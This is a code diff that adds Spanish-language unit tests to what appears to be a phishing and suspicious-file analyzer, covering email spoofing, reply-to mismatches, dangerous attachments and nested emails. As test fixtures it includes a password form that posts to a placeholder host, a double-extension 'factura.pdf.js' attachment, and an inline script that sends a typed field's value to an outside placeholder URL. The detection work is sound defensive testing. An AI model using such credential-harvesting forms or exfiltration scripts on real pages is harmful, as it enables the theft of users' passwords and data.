@@ -176,5 +176,68 @@ class EngineTests(unittest.TestCase):
         r = analyze(b"<html><body><form><input type='password'></form></body></html>", "factura.pdf")
         self.assertIn("file.extension_mismatch", [s["id"] for s in r["signals"]])
 
+
+def mail(headers, body="Hola, te comparto la agenda de la reunión.", attachments=()):
+    from email.message import EmailMessage
+    msg = EmailMessage()
+    for key, value in headers.items():
+        msg[key] = value
+    msg.set_content(body)
+    for name, data, mime in attachments:
+        maintype, subtype = mime.split("/")
+        msg.add_attachment(data, maintype=maintype, subtype=subtype, filename=name)
+    return msg.as_bytes()
+
+
+BASE_HEADERS = {"From": "Ana Pérez <ana@empresa.example.com>", "To": "equipo@empresa.example.com",
+                "Subject": "Agenda", "Date": "Mon, 7 Dec 2026 09:00:00 -0600", "Message-ID": "<1@empresa.example.com>"}
+
+
+class EmailTests(unittest.TestCase):
+    def ids(self, report):
+        return {s["id"] for s in report["signals"]}
+
+    def test_demo_email_explains_spoofing(self):
+        r = analyze((SAMPLES / "correo_sospechoso.eml").read_bytes(), "correo_sospechoso.eml")
+        self.assertEqual((r["file"]["type"], r["status"], r["risk"]), ("eml", "complete", "high"))
+        self.assertTrue({"email.display_name_spoof", "email.reply_to_mismatch", "email.auth_fail", "html.link_mismatch"} <= self.ids(r))
+        self.assertEqual(r["details"]["attachments"][0]["name"], "estado_de_cuenta.pdf")
+        self.assertEqual(r["details"]["attachments"][0]["score"], 0)
+
+    def test_ordinary_email_has_no_signals(self):
+        headers = dict(BASE_HEADERS, **{"Authentication-Results": "mx.empresa.example.com; spf=pass; dkim=pass; dmarc=pass"})
+        r = analyze(mail(headers), "agenda.eml")
+        self.assertEqual((r["file"]["type"], r["score"], r["status"]), ("eml", 0, "complete"))
+
+    def test_same_organization_reply_to_is_not_flagged(self):
+        r = analyze(mail(dict(BASE_HEADERS, **{"Reply-To": "soporte@ayuda.empresa.example.com"})), "a.eml")
+        self.assertNotIn("email.reply_to_mismatch", self.ids(r))
+
+    def test_attachments_are_analyzed_with_the_same_engine(self):
+        form = b"<html><body><form action='https://x.example.invalid/r'><input type='password'></form></body></html>"
+        r = analyze(mail(BASE_HEADERS, attachments=[("acceso.html", form, "text/html"), ("factura.pdf.js", b"// inofensivo", "application/javascript")]), "a.eml")
+        self.assertTrue({"html.password", "html.credential_destination", "email.dangerous_attachment", "file.double_extension"} <= self.ids(r))
+        evidence = next(s for s in r["signals"] if s["id"] == "html.password")["evidence"][0]
+        self.assertTrue(evidence.startswith("Adjunto acceso.html:"))
+
+    def test_nested_email_is_listed_but_not_recursed(self):
+        inner = mail(BASE_HEADERS, attachments=[("acceso.html", b"<html><form><input type='password'></form></html>", "text/html")])
+        r = analyze(mail(BASE_HEADERS, attachments=[("reenviado.eml", inner, "application/octet-stream")]), "a.eml")
+        self.assertEqual(r["details"]["attachments"][0]["kind"], "eml")
+        self.assertNotIn("html.password", self.ids(r))
+        self.assertTrue(any("no se analizó" in w for w in r["warnings"]))
+
+    def test_text_that_starts_like_a_header_is_still_text(self):
+        r = analyze(b"From: notas personales\nlista de compras", "notas.txt")
+        self.assertEqual(r["file"]["type"], "text")
+
+    def test_script_that_sends_typed_data_is_flagged(self):
+        page = b"<html><body><input id='p'><script>fetch('https://r.example.invalid/x',{method:'POST',body:p.value})</script></body></html>"
+        self.assertIn("html.script_exfil", self.ids(analyze(page, "p.html")))
+
+    def test_script_without_typed_data_is_not_flagged(self):
+        page = b"<html><body><script>fetch('https://cdn.example.invalid/datos.json').then(r=>r.json())</script></body></html>"
+        self.assertNotIn("html.script_exfil", self.ids(analyze(page, "p.html")))
+
 if __name__=="__main__":
     unittest.main()
